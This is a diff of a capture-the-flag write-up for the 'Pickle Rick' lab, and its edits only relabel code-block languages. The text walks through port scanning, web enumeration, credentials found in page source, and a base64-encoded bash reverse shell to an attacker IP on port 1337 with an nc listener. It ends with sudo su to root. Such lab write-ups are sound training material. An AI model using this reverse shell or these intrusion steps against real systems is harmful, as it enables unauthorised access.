@@ -19,7 +19,7 @@ title: Pickle Rick
 
 - **TTL=62** matches the expected **TTL** for **Linux OS** 2 hops away
 
-```bash
+```console
 ❯ ping -c1 10.82.141.35
 [...]
 64 bytes from 10.82.141.35: icmp_seq=1 ttl=62 time=79.0 ms
@@ -29,7 +29,7 @@ title: Pickle Rick
 
 - Open Ports
 
-```bash
+```console
 $ nmap -p- --min-rate 10000 -oN nmap/allTCP 10.82.141.35
 
 PORT   STATE SERVICE
@@ -39,7 +39,7 @@ PORT   STATE SERVICE
 
 - Service Version
 
-```bash
+```console
 $ nmap -p22,80 --reason -sVC -oN nmap/allTCP-sVC 10.82.141.35
 
 22/tcp open  ssh     syn-ack ttl 62
@@ -53,7 +53,7 @@ Apache httpd 2.4.41 ((Ubuntu))
 
 ## SSH (22)
 
-```bash
+```text
 # From Nmap
 
 22/tcp open  ssh     syn-ack ttl 62 
@@ -62,7 +62,7 @@ OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 (Ubuntu Linux; protocol 2.0)
 
 ### Package Footprinting
 
-```bash
+```text
 # Web Search:
 x86_64 OpenSSH "8.2p1" "4ubuntu0.11"
 ```
@@ -81,14 +81,14 @@ openssh (1:8.2p1-4ubuntu0.11) focal-security; urgency=medium
 
 ### OS Footprinting
 
-```
+```text
 # Web Search:
 ubuntu codenames
 ```
 
 https://ubuntu.com/project/docs/release-team/list-of-releases/
 
-```bash
+```text
 # Looking for focal
 Ubuntu 20.04 LTS - Focal Fossa
 ```
@@ -99,7 +99,7 @@ Ubuntu 20.04 LTS - Focal Fossa
 
 - **Key based authentication**
 
-```
+```console
 $ ssh root@10.82.141.35
 The authenticity of host '10.82.141.35 (10.82.141.35)' can't be established.
 ED25519 key fingerprint is: SHA256:ahBw02MjAn6eyAQEEfe951UjfUcj1wuy3jadFa5EkfQ
@@ -109,7 +109,7 @@ root@10.82.141.35: Permission denied (publickey).
 
 ## HTTP (80)
 
-```bash
+```text
 # From Nmap
 
 80/tcp open  http    syn-ack ttl 62 
@@ -122,7 +122,7 @@ Apache httpd 2.4.41 ((Ubuntu))
 - Version identified based on **404 error page**
 - Reference: https://0xdf.gitlab.io/cheatsheets/404#apache--httpd
 
-```html
+```console
 $ curl http://10.82.141.35/404-page-source
 
 <!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
@@ -156,7 +156,7 @@ $ curl http://10.82.141.35/404-page-source
 
 ### Potential Users
 
-```bash
+```text
 R1ckRul3s 	# From comment in Page Source
 Rick		# Character from the sitcom
 Morty 		# Web message addressed to him
@@ -164,7 +164,7 @@ Morty 		# Web message addressed to him
 
 ### Enum files
 
-```bash
+```console
 $ feroxbuster -u http://10.82.141.35/ -x html,php,txt,js \
 -o enumFiles-fuzzing
 
@@ -192,14 +192,14 @@ $ cat enumFiles-fuzzing \
 
 ### Interesting files
 
-```bash
+```text
 http://10.82.141.35/robots.txt  # not listed by nmap?
 http://10.82.141.35/login.php 	# probably a login form
 ```
 
 ### /robots.txt
 
-```bash
+```console
 $ curl http://10.82.141.35/robots.txt -sO
 
 $ cat robots.txt
@@ -230,7 +230,7 @@ uaFZNakExVkcxS1NHVkliRmhoTVhCb1ZsWmFWMVpWTVVWaGVqQT0== -->
 
 - Decoding base64
 
-```bash
+```console
 $ echo Vm1wR1UxTnRWa2RUV0d4VFlrZFNjRlV3V2t0alJsWnlWbXQwVkUxV1d\
 uaFZNakExVkcxS1NHVkliRmhoTVhCb1ZsWmFWMVpWTVVWaGVqQT0== | base64 -d
 
@@ -257,7 +257,7 @@ R1ckRul3s:Wubbalubbadubdub
 http://10.82.141.35/portal.php 
 
 
-```
+```console
 $ ls
 
 Sup3rS3cretPickl3Ingred.txt
@@ -282,7 +282,7 @@ https://www.revshells.com/
 
 - Encoding as **base64** (only alphanumeric)
 
-```bash 
+```console
 $ echo '/bin/bash -i >& /dev/tcp/192.168.129.182/1337 0>&1' | base64
 L2Jpbi9iYXNoIC1pID4mIC9kZXYvdGNwLzE5Mi4xNjguMTI5LjE4Mi8xMzM3IDA+JjEK
 
@@ -305,7 +305,7 @@ echo L2Jpbi9iYXNoIC1pID4mIC9kZXYvdGNwLzE5Mi4xNjguMTI5LjE4Mi8xMzM3ICAwPiYxICAK | 
 ```
 
 
-```bash
+```console
 $ nc -nvlp 1337
 listening on [any] 1337 ...
 connect to [192.168.129.182] from (UNKNOWN) [10.82.141.35] 35310
@@ -320,12 +320,12 @@ https://hacktricks.wiki/en/generic-hacking/reverse-shells/full-ttys.html
 
 ## Post-Exploitation
 
-```bash
+```console
 www-data:/home/rick$ id
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-```bash
+```console
 www-data:/var/www/html$ ls -l
 total 32
 -rwxr-xr-x 1 ubuntu ubuntu   17 Feb 10  2019 Sup3rS3cretPickl3Ingred.txt
@@ -340,7 +340,7 @@ drwxrwxr-x 2 ubuntu ubuntu 4096 Feb 10  2019 assets
 
 - 1st Ingredient (Question)
 
-```bash
+```console
 www-data:/var/www/html$ wc -c Sup3rS3cretPickl3Ingred.txt 
 17 Sup3rS3cretPickl3Ingred.txt
 
@@ -349,7 +349,7 @@ www-data:/var/www/html$ cat Sup3rS3cretPickl3Ingred.txt
 ```
 - Reading clue.txt
 
-```bash
+```console
 www-data:/var/www/html$ cat clue.txt
 
 # Look around the file system for the other ingredient.
@@ -357,7 +357,7 @@ www-data:/var/www/html$ cat clue.txt
 
 ### Users with a shell
 
-```bash
+```console
 www-data:/var/www/html$ cat /etc/passwd | grep 'sh$'
 
 root:x:0:0:root:/root:/bin/bash
@@ -370,7 +370,7 @@ ubuntu:x:1000:1000:Ubuntu:/home/ubuntu:/bin/bash
 find / -name '*ingred*' 2>/dev/null
 ```
 
-```bash
+```console
 www-data:/var/www/html$ wc -c '/home/rick/second ingredients'
 13 /home/rick/second ingredients
 
@@ -380,7 +380,7 @@ www-data:/var/www/html$ cat '/home/rick/second ingredients'
 
 ### SUDO Permissions
 
-```bash
+```console
 www-data:/home/rick$ sudo -l
 
 Matching Defaults entries for www-data on ip-10-82-141-35:
@@ -392,7 +392,7 @@ User www-data may run the following commands on ip-10-82-141-35:
 
 ### Privesc as root (SUDO)
 
-```bash
+```console
 www-data:/home/rick$ sudo su
 
 root:/home/rick# id
@@ -401,7 +401,7 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ### Root Flag (3rd ingredient)
 
-```bash
+```console
 root:/home/rick# cd /root/
 
 root:~# ls -l
